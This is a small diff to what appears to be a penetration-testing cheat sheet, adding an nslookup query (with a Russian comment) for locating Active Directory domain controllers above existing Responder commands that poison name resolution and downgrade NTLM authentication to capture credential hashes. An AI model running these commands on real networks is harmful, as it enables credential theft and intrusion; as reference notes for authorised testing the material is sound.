@@ -1,3 +1,7 @@
+# поиск контроллеров домена
+nslookup -type=srv _ldap._tcp.dc._msdcs.domain.local
+
+
 responder -I <Iface> #Default conf
 responder -I <Iface> -P -r -v #More chances but might break things
 responder -I <Iface> --lm --disable-ess #Downgrade NTLM authntication if possible and force ESS downgrade
